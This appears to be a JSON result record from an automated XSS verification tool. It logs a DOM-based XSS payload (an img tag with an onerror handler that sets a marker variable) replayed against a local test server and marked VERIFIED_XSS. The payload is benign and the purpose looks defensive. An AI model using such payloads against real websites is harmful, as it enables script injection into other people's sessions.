@@ -1,0 +1,53 @@
+{
+  "runId": "1795787157519-dom",
+  "vector": "dom",
+  "target": "http://127.0.0.1:60040/dom?message=%3Cimg%20src%3Dx%20onerror%3D%22window.__prooflockExecuted%3D'dom'%22%3E",
+  "startedAt": "2026-11-27T13:45:57.519Z",
+  "payload": "<img src=x onerror=\"window.__prooflockExecuted='dom'\">",
+  "consoleEvents": [
+    {
+      "type": "error",
+      "text": "Failed to load resource: the server responded with a status of 404 (Not Found)"
+    }
+  ],
+  "networkEvents": [
+    {
+      "event": "request",
+      "method": "GET",
+      "url": "http://127.0.0.1:60040/dom?message=%3Cimg%20src%3Dx%20onerror%3D%22window.__prooflockExecuted%3D%27dom%27%22%3E",
+      "postData": null
+    },
+    {
+      "event": "response",
+      "status": 200,
+      "url": "http://127.0.0.1:60040/dom?message=%3Cimg%20src%3Dx%20onerror%3D%22window.__prooflockExecuted%3D%27dom%27%22%3E"
+    },
+    {
+      "event": "request",
+      "method": "GET",
+      "url": "http://127.0.0.1:60040/dom.js",
+      "postData": null
+    },
+    {
+      "event": "response",
+      "status": 200,
+      "url": "http://127.0.0.1:60040/dom.js"
+    },
+    {
+      "event": "request",
+      "method": "GET",
+      "url": "http://127.0.0.1:60040/x",
+      "postData": null
+    },
+    {
+      "event": "response",
+      "status": 404,
+      "url": "http://127.0.0.1:60040/x"
+    }
+  ],
+  "domSnapshot": "<img src=\"x\" onerror=\"window.__prooflockExecuted='dom'\">",
+  "exploitExecuted": true,
+  "status": "VERIFIED_XSS",
+  "screenshot": "xss_replay_1795787157519-dom.png",
+  "completedAt": "2026-11-27T13:45:57.624Z"
+}
